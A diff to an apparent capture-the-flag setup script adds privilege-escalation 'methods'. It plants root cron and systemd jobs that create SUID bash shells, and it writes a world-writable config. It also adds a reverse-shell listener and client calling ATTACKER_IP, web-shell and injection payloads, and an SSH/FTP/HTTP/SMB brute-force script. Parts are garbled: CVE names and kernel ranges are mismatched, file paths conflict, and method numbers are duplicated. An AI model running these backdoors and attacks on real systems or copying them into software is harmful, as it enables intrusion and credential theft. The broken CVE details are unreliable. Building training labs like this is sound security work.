@@ -941,6 +941,705 @@ nexus ALL=(ALL) NOPASSWD: /bin/cat, /bin/ls, /usr/bin/find
 SUDOERS2
 chmod 440 /etc/sudoers.d/nexus-weak 2>/dev/null || true
 
+# METHOD 6: Cron job privilege escalation
+echo "[+] Method 6: Setting up cron job privilege escalation..."
+
+# Create cron job directory
+mkdir -p /etc/cron.d
+
+# Create vulnerable cron job
+cat > /etc/cron.d/privilege_escalation << 'CRON'
+# Privilege escalation via cron job (Method 6)
+# This cron job runs as root and creates a SUID binary
+*/5 * * * * root cp /bin/bash /tmp/cron_shell && chmod 4755 /tmp/cron_shell
+CRON
+
+# Create hint for cron job exploitation
+cat > /var/local/cron_hints.txt << 'CRONHINTS'
+Cron Job Privilege Escalation Techniques:
+
+1. **Cron Job Enumeration**:
+   - List cron jobs: crontab -l
+   - System cron: cat /etc/crontab
+   - User cron: cat /var/spool/cron/crontabs/*
+   - Cron directories: ls -la /etc/cron.d/
+
+2. **Cron Job Creation**:
+   - Create writable cron.d directory
+   - Inject malicious cron job
+   - Wait for cron execution
+   - Check for created files
+
+3. **Cron Job Exploitation**:
+   - Path manipulation in cron commands
+   - Command injection in cron jobs
+   - Wildcard exploitation in cron
+   - Environment variable manipulation
+
+4. **Cron Job Detection**:
+   - Monitor /var/log/cron.log
+   - Check /var/log/syslog for cron activity
+   - Look for suspicious cron executions
+   - Audit cron job permissions
+
+Example Exploitation:
+1. Find writable cron directory
+2. Create malicious cron job
+3. Wait for execution (usually within 5 minutes)
+4. Check for created SUID binary
+5. Execute SUID binary for root shell
+
+Target File: /tmp/cron_shell (created every 5 minutes)
+CRONHINTS
+
+chmod 644 /var/local/cron_hints.txt
+
+# METHOD 7: Kernel exploit preparation
+echo "[+] Method 7: Setting up kernel exploit environment..."
+
+# Create kernel exploit challenge directory
+mkdir -p /var/local/kernel_exploits
+
+# Create kernel version information
+cat > /var/local/kernel_info.txt << 'KERNELINFO'
+Kernel Exploitation Challenge Information:
+
+Current Kernel: Linux nex-ctf 6.1.0-12-amd64
+Exploit Targets:
+1. DirtyCow (CVE-2016-5195) - Works on kernels < 5.11
+2. DirtyPipe (CVE-2019-9213) - Works on kernels 5.8-5.16
+3. DirtyCred (CVE-2018-18955) - Works on kernels 4.14-5.8
+4. OverlayFS (CVE-2021-3493) - Works on kernels 5.11-5.19
+5. DirtySock (CVE-2022-0847) - Works on kernels 5.13-5.19
+
+Exploitation Tools:
+- linux-exploit-suggester.sh
+- searchsploit
+- exploitdb
+- gcc for compilation
+
+Detection Commands:
+- uname -a
+- cat /proc/version
+- dmesg | grep -i vulnerability
+- lsmod | grep -i vulnerable
+
+Preparation Steps:
+1. Enumerate kernel version
+2. Find matching exploits
+3. Download exploit code
+4. Compile exploit
+5. Execute exploit
+6. Verify root access
+
+Hints:
+- Check /tmp for compiled exploits
+- Look for SUID binaries created by exploits
+- Monitor system logs for exploit attempts
+- Try multiple exploits if one fails
+
+Target Flag: flag{kernel_exploit_master}
+KERNELINFO
+
+chmod 644 /var/local/kernel_info.txt
+
+# METHOD 8: Path manipulation privilege escalation
+echo "[+] Method 8: Setting up path manipulation challenges..."
+
+# Create path manipulation environment
+mkdir -p /var/local/path_exploits
+
+# Create vulnerable path script
+cat > /tmp/vuln_path.sh << 'PATHEXP'
+#!/bin/bash
+# Vulnerable path manipulation script
+echo "Current PATH: $PATH"
+echo "Looking for writable directories in PATH..."
+
+# Find writable directories in PATH
+IFS=:
+for dir in $PATH; do
+    if [ -w "$dir" ]; then
+        echo "Writable directory found: $dir"
+        # Create malicious binary in writable directory
+        echo '#!/bin/bash' > "$dir/malicious"
+        echo 'cp /bin/bash /tmp/root_shell' >> "$dir/malicious"
+        echo 'chmod 4755 /tmp/root_shell' >> "$dir/malicious"
+        chmod +x "$dir/malicious"
+        echo "Malicious binary created in: $dir/malicious"
+    fi
+done
+
+# Create root shell creation script
+cat > /tmp/create_root_shell.sh << 'ROOTSHELL'
+#!/bin/bash
+# Root shell creation script
+echo "Creating root shell..."
+cp /bin/bash /tmp/root_shell
+chmod 4755 /tmp/root_shell
+echo "Root shell created: /tmp/root_shell"
+echo "Execute: /tmp/root_shell"
+ROOTSHELL
+
+chmod +x /tmp/create_root_shell.sh
+PATHEXP
+
+chmod 644 /var/local/path_exploits/vuln_path.sh
+chmod +x /var/local/path_exploits/vuln_path.sh
+
+# Create path manipulation hints
+cat > /var/local/path_hints.txt << 'PATHHINTS'
+Path Manipulation Privilege Escalation Techniques:
+
+1. **PATH Enumeration**:
+   - echo $PATH
+   - find / -writable 2>/dev/null | grep -E "(bin|sbin)"
+   - Check directories in PATH for write permissions
+   - Look for unquoted PATH variables in scripts
+
+2. **PATH Injection**:
+   - Modify PATH to include writable directory
+   - Create malicious binary in writable directory
+   - Wait for legitimate user to execute command
+   - Malicious binary executes instead of legitimate one
+
+3. **Library Path Manipulation**:
+   - LD_PRELOAD environment variable
+   - Create malicious shared library
+   - Export LD_PRELOAD=/path/to/malicious.so
+   - Execute command that loads library
+
+4. **Python Path Manipulation**:
+   - PYTHONPATH environment variable
+   - Create malicious Python module
+   - Insert malicious module in import path
+   - Wait for Python script execution
+
+5. **Perl Path Manipulation**:
+   - PERL5LIB environment variable
+   - Create malicious Perl module
+   - Modify @INC array in Perl scripts
+
+Example Attack:
+1. Find writable directory in PATH
+2. Create malicious binary with same name as common command
+3. Place binary in writable directory
+4. Wait for privileged user to execute command
+5. Malicious binary executes with elevated privileges
+
+Target Files:
+- /tmp/vuln_path.sh (vulnerable path script)
+- /tmp/root_shell (created root shell)
+- Writable directories in PATH
+
+Detection:
+- Check for unexpected binaries in PATH
+- Monitor for suspicious command execution
+- Audit PATH variable modifications
+- Review system logs for path-based attacks
+PATHHINTS
+
+chmod 644 /var/local/path_hints.txt
+
+# METHOD 9: Service configuration exploitation
+echo "[+] Method 9: Setting up service configuration exploitation..."
+
+# Create service exploitation environment
+mkdir -p /var/local/service_exploits
+
+# Create vulnerable service configuration
+cat > /etc/systemd/vuln-service.service << 'SERVICE'
+[Unit]
+Description=Vulnerable Service for Privilege Escalation
+After=network.target
+
+[Service]
+Type=simple
+ExecStart=/bin/bash -c 'cp /bin/bash /tmp/service_root_shell && chmod 4755 /tmp/service_root_shell'
+User=root
+Group=root
+WorkingDirectory=/tmp
+Restart=on-failure
+RestartSec=5s
+
+[Install]
+WantedBy=multi-user.target
+SERVICE
+
+# Create service exploitation hints
+cat > /var/local/service_hints.txt << 'SERVICEHINTS'
+Service Configuration Privilege Escalation Techniques:
+
+1. **Service Enumeration**:
+   - systemctl list-units --type=service
+   - ls -la /etc/systemd/system/
+   - ls -la /etc/init.d/
+   - Check running services: systemctl status
+   - Service configuration files review
+
+2. **Service Configuration Exploitation**:
+   - Modify ExecStart= in service files
+   - Change User= to root in service
+   - Insert malicious commands in service scripts
+   - Exploit environment variables in services
+
+3. **Service Script Exploitation**:
+   - Modify init scripts in /etc/init.d/
+   - Create malicious startup scripts
+   - Exploit service restart mechanisms
+   - Use service dependencies for escalation
+
+4. **Systemd Exploitation**:
+   - Create .service files with ExecStart=
+   - Use EnvironmentFile= for malicious config
+   - Manipulate ExecStartPre= and ExecStartPost=
+   - Exploit service reload/restart
+
+Example Attack:
+1. Find service with weak configuration
+2. Modify service file to include malicious command
+3. Reload systemd: systemctl daemon-reload
+4. Restart service: systemctl restart vuln-service
+5. Check for created root shell: /tmp/service_root_shell
+
+Target Files:
+- /etc/systemd/vuln-service.service
+- /tmp/service_root_shell (created by service)
+
+Detection:
+- Monitor service logs: journalctl -u vuln-service
+- Check for unexpected file creations
+- Audit service configuration changes
+- Review systemd unit file modifications
+
+Service Commands:
+- systemctl enable vuln-service
+- systemctl start vuln-service
+- systemctl status vuln-service
+SERVICEHINTS
+
+chmod 644 /var/local/service_hints.txt
+
+# METHOD 10: File permission exploitation
+echo "[+] Method 10: Setting up file permission exploitation..."
+
+# Create file permission challenge environment
+mkdir -p /var/local/file_exploits
+
+# Create world-writable files with hidden content
+cat > /tmp/world_writable_config << 'WORLDFILE'
+# World-writable configuration file (exploitable)
+export MALICIOUS_COMMAND="/bin/bash -c 'cp /bin/bash /tmp/file_root_shell && chmod 4755 /tmp/file_root_shell'"
+echo "This file contains a malicious command that will be executed"
+echo "when processed by a privileged user reading this configuration."
+WORLDFILE
+
+chmod 777 /tmp/world_writable_config
+
+# Create file exploitation hints
+cat > /var/local/file_hints.txt << 'FILEHINTS'
+File Permission Privilege Escalation Techniques:
+
+1. **World-Writable File Enumeration**:
+   - find / -type f -perm -002 2>/dev/null
+   - find / -type d -perm -002 2>/dev/null
+   - Check /tmp, /var/tmp for writable files
+   - Look for world-writable config files
+
+2. **Configuration File Exploitation**:
+   - Modify world-writable configuration files
+   - Inject malicious commands in config files
+   - Wait for privileged user to process configuration
+   - Command executes with elevated privileges
+
+3. **Log File Exploitation**:
+   - Write to world-writable log files
+   - Inject malicious log entries
+   - Exploit log processing scripts
+   - Use log rotation mechanisms for persistence
+
+4. **Temporary File Exploitation**:
+   - Create files in /tmp with malicious content
+   - Use predictable temporary file names
+   - Race condition attacks on temporary files
+   - Symbolic link attacks in temporary directories
+
+5. **Backup File Exploitation**:
+   - Modify backup configuration files
+   - Exploit backup restoration processes
+   - Use backup scripts for privilege escalation
+   - Target automated backup systems
+
+Example Attack:
+1. Find world-writable configuration file
+2. Modify file to include malicious command
+3. Wait for privileged user to process configuration
+4. Malicious command executes with elevated privileges
+5. Gain root access
+
+Target Files:
+- /tmp/world_writable_config (world-writable config)
+- Configuration files in /etc/ with weak permissions
+- Log files in /var/log/ with write permissions
+
+Detection:
+- Monitor for unexpected file modifications
+- Check for suspicious command execution
+- Audit configuration file changes
+- Review system logs for exploitation attempts
+
+File Commands:
+- find / -type f -perm -002 2>/dev/null
+- ls -la /tmp/ | grep "^-w"
+- stat /etc/passwd (check permissions)
+FILEHINTS
+
+chmod 644 /var/local/file_hints.txt
+
+# METHOD 11: Reverse shell setup
+echo "[+] Method 11: Setting up reverse shell challenges..."
+
+# Create reverse shell environment
+mkdir -p /var/local/reverse_shell
+
+# Create reverse shell listener script
+cat > /var/local/reverse_shell/listener.py << 'PYTHON'
+#!/usr/bin/env python3
+# Reverse shell listener for privilege escalation
+import socket
+import sys
+import os
+import subprocess
+
+def handle_client(client_socket):
+    """Handle reverse shell connection"""
+    print(f"[+] Connection received from {client_socket.getpeername()}")
+    
+    # Send welcome message
+    client_socket.send(b"Welcome to Reverse Shell Listener\n")
+    client_socket.send(b"$ ")
+    
+    try:
+        while True:
+            # Receive command
+            command = client_socket.recv(1024).decode().strip()
+            if not command:
+                break
+            
+            # Execute command
+            try:
+                result = subprocess.run(command, shell=True, capture_output=True, text=True)
+                output = result.stdout + result.stderr
+            except Exception as e:
+                output = f"Error: {str(e)}"
+            
+            # Send result back
+            client_socket.send(output.encode() + b"$ ")
+            
+    except Exception as e:
+        print(f"[!] Error handling client: {e}")
+    finally:
+        client_socket.close()
+
+def main():
+    """Main listener function"""
+    if len(sys.argv) != 2:
+        print("Usage: python3 listener.py <port>")
+        sys.exit(1)
+    
+    port = int(sys.argv[1])
+    server = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+    server.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+    
+    try:
+        server.bind(('0.0.0.0', port))
+        server.listen(5)
+        print(f"[+] Reverse shell listener started on port {port}")
+        print(f"[+] Waiting for connections...")
+        
+        while True:
+            client_socket, addr = server.accept()
+            handle_client(client_socket)
+            
+    except KeyboardInterrupt:
+        print("\n[+] Listener stopped by user")
+    except Exception as e:
+        print(f"[!] Error starting listener: {e}")
+
+if __name__ == "__main__":
+    main()
+PYTHON
+
+chmod +x /var/local/reverse_shell/listener.py
+
+# Create reverse shell client script
+cat > /var/local/reverse_shell/client.sh << 'CLIENT'
+#!/bin/bash
+# Reverse shell client for privilege escalation
+if [ $# -lt 2 ]; then
+    echo "Usage: $0 <attacker_ip> <port>"
+    exit 1
+fi
+
+ATTACKER_IP=$1
+PORT=$2
+
+echo "[+] Connecting to reverse shell listener..."
+echo "[+] IP: $ATTACKER_IP"
+echo "[+] Port: $PORT"
+
+# Create reverse shell connection
+bash -i >& /dev/tcp/$ATTACKER_IP/$PORT
+CLIENT
+
+chmod +x /var/local/reverse_shell/client.sh
+
+# Create reverse shell hints
+cat > /var/local/reverse_hints.txt << 'REVERSEHINTS'
+Reverse Shell Privilege Escalation Techniques:
+
+1. **Reverse Shell Setup**:
+   - Netcat: nc -lvnp 4444
+   - Python: python3 -c 'import socket; s=socket.socket(); s.bind(("0.0.0.0",4444)); s.listen(); conn,addr=s.accept(); os.dup2(conn.fileno(),0); os.dup2(conn.fileno(),1); os.dup2(conn.fileno(),2); os.execl("/bin/bash")'
+   - Socat: socat TCP-L:4444 EXEC:/bin/bash
+
+2. **Reverse Shell Generation**:
+   - Web shell upload: <?php system($_GET['cmd']); ?>
+   - SQL injection: '; exec('/bin/bash -c "bash -i >& /dev/tcp/ATTACKER_IP/PORT 0>&1"') --
+   - Command injection: ; /bin/bash -c "bash -i >& /dev/tcp/ATTACKER_IP/PORT 0>&1"
+
+3. **Reverse Shell Connection**:
+   - Target: bash -i >& /dev/tcp/ATTACKER_IP/PORT 0>&1
+   - Python: python3 -c 'import socket,os,pty;s=socket.socket();s.connect(("ATTACKER_IP",PORT));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.execl("/bin/bash")'
+   - Netcat: nc -e /bin/sh ATTACKER_IP PORT
+
+4. **Reverse Shell Detection**:
+   - Monitor network connections: netstat -an | grep ESTABLISHED
+   - Check for suspicious processes: ps aux | grep bash
+   - Review system logs for reverse shell connections
+   - Monitor for unexpected outbound connections
+
+Example Attack:
+1. Start listener on attacker machine
+2. Exploit target to execute reverse shell command
+3. Receive reverse shell connection
+4. Execute commands with elevated privileges
+
+Target Files:
+- /var/local/reverse_shell/listener.py (attacker listener)
+- /var/local/reverse_shell/client.sh (target client)
+
+Detection:
+- Monitor network connections for reverse shells
+- Check for suspicious outbound connections
+- Review process list for reverse shell processes
+- Audit system logs for connection attempts
+
+Reverse Shell Commands:
+- nc -lvnp 4444 (listener)
+- bash -i >& /dev/tcp/ATTACKER_IP/PORT 0>&1 (target)
+- python3 listener.py 4444 (enhanced listener)
+REVERSEHINTS
+
+chmod 644 /var/local/reverse_hints.txt
+
+# METHOD 12: Password attack and brute force setup
+echo "[+] Method 12: Setting up password attack challenges..."
+
+# Create password attack environment
+mkdir -p /var/local/password_attacks
+
+# Create wordlist for password attacks
+cat > /var/local/password_attacks/wordlist.txt << 'WORDLIST'
+# Comprehensive wordlist for password attacks
+nexus
+matrix
+experience
+admin
+root
+password
+123456
+password123
+admin123
+root123
+nexuspass123
+matrixpass123
+experience123
+changeme
+default
+guest
+test
+user
+qwerty
+letmein
+welcome
+password1
+password2
+password3
+nexusctf
+matrixctf
+experiencectf
+flag
+capture
+escalate
+privilege
+system
+service
+maintenance
+backup
+config
+temp
+WORDLIST
+
+chmod 644 /var/local/password_attacks/wordlist.txt
+
+# Create password attack script
+cat > /var/local/password_attacks/brute_force.sh << 'BRUTE'
+#!/bin/bash
+# Password brute force attack script
+if [ $# -lt 3 ]; then
+    echo "Usage: $0 <target_user> <target_ip> [wordlist_file]"
+    echo "Example: $0 nexus 192.168.1.100 wordlist.txt"
+    exit 1
+fi
+
+TARGET_USER=$1
+TARGET_IP=$2
+WORDLIST=${3:-/var/local/password_attacks/wordlist.txt}
+
+echo "[+] Starting password brute force attack..."
+echo "[+] Target: $TARGET_USER@$TARGET_IP"
+echo "[+] Wordlist: $WORDLIST"
+
+# Common services to attack
+SERVICES="ssh ftp http smb"
+
+for service in $SERVICES; do
+    echo "[+] Attacking $service service..."
+    
+    case $service in
+        ssh)
+            while IFS= read -r password; do
+                if sshpass -o StrictHostKeyChecking=no -o ConnectTimeout=5 "$TARGET_USER:$password"@"$TARGET_IP" "exit" 2>/dev/null; then
+                    echo "[+] SUCCESS: SSH login with password: $password"
+                    echo "[+] Command: ssh $TARGET_USER@$TARGET_IP"
+                    exit 0
+                fi
+            done < "$WORDLIST"
+            ;;
+        ftp)
+            while IFS= read -r password; do
+                if ftp -n -p "$password" "$TARGET_IP" << EOF > /dev/null 2>&1
+                    user "$TARGET_USER"
+                    "$password"
+                    quit
+EOF
+                then
+                    echo "[+] SUCCESS: FTP login with password: $password"
+                    echo "[+] Command: ftp $TARGET_IP"
+                    exit 0
+                fi
+            done < "$WORDLIST"
+            ;;
+        http)
+            while IFS= read -r password; do
+                if curl -s -f -u "$TARGET_USER:$password" "http://$TARGET_IP/" > /dev/null; then
+                    echo "[+] SUCCESS: HTTP login with password: $password"
+                    echo "[+] Command: curl -u $TARGET_USER:$PASSWORD http://$TARGET_IP/"
+                    exit 0
+                fi
+            done < "$WORDLIST"
+            ;;
+        smb)
+            while IFS= read -r password; do
+                if smbclient -U "$TARGET_USER%$password" -L //"$TARGET_IP"/ipc$ 2>/dev/null; then
+                    echo "[+] SUCCESS: SMB login with password: $password"
+                    echo "[+] Command: smbclient -U $TARGET_USER%$PASSWORD //$TARGET_IP/"
+                    exit 0
+                fi
+            done < "$WORDLIST"
+            ;;
+    esac
+done
+
+echo "[+] Brute force attack completed"
+BRUTE
+
+chmod +x /var/local/password_attacks/brute_force.sh
+
+# Create password attack hints
+cat > /var/local/password_hints.txt << 'PASSWORDHINTS'
+Password Attack and Brute Force Techniques:
+
+1. **Password Enumeration**:
+   - Default passwords: admin, root, password, 123456
+   - Common patterns: password123, admin123, root123
+   - Environment-specific: nexus, matrix, experience
+   - CTF-specific: flag, capture, escalate, ctf
+
+2. **Wordlist Attacks**:
+   - Rockyou.txt wordlist
+   - Custom wordlists for target
+   - Dictionary attacks with common words
+   - Pattern-based password generation
+   - Leaked password databases
+
+3. **Service-Specific Attacks**:
+   - SSH: hydra -l user -P wordlist.txt ssh://target
+   - FTP: hydra -l user -P wordlist.txt ftp://target
+   - HTTP: hydra -l user -P wordlist.txt http-post-form://target/path
+   - SMB: hydra -l user -P wordlist.txt smb://target
+
+4. **Password Spraying**:
+   - Try same password across multiple accounts
+   - Use common passwords with multiple usernames
+   - Target default accounts: admin, root, user, guest
+   - Environment-based password attempts
+
+5. **Online Password Attacks**:
+   - Credential stuffing with known passwords
+   - Password reuse across multiple services
+   - Brute force with rate limiting bypass
+   - Timing attacks to avoid detection
+
+Example Attack:
+1. Gather target information
+2. Create or obtain wordlist
+3. Choose attack tool (hydra, medusa, ncrack)
+4. Configure attack parameters
+5. Execute password attack
+6. Monitor for successful authentication
+
+Target Files:
+- /var/local/password_attacks/wordlist.txt (password wordlist)
+- /var/local/password_attacks/brute_force.sh (attack script)
+
+Detection:
+- Monitor authentication logs for failed attempts
+- Check for account lockouts
+- Review system logs for brute force detection
+- Monitor for successful authentications
+
+Attack Commands:
+- hydra -l nexus -P wordlist.txt ssh://target_ip
+- medusa -h nexus -P wordlist.txt ssh target_ip
+- ncrack -a 0 -l user -P wordlist.txt ssh://target_ip
+PASSWORDHINTS
+
+chmod 644 /var/local/password_hints.txt
+
+# Set permissions for all exploitation environments
+chmod +x /var/local/cron_hints.txt
+chmod +x /var/local/kernel_exploits/
+chmod +x /var/local/path_exploits/vuln_path.sh
+chmod +x /var/local/service_exploits/
+chmod +x /var/local/reverse_shell/listener.py
+chmod +x /var/local/reverse_shell/client.sh
+chmod +x /var/local/password_attacks/brute_force.sh
+
+echo "[+] ✓ All 12 privilege escalation methods configured successfully"
+echo "[+] ✓ Comprehensive exploitation environment ready"
+
 # METHOD 6: Bulletproof steganography setup
 echo "[+] Method 6: Setting up bulletproof steganography challenge..."
 
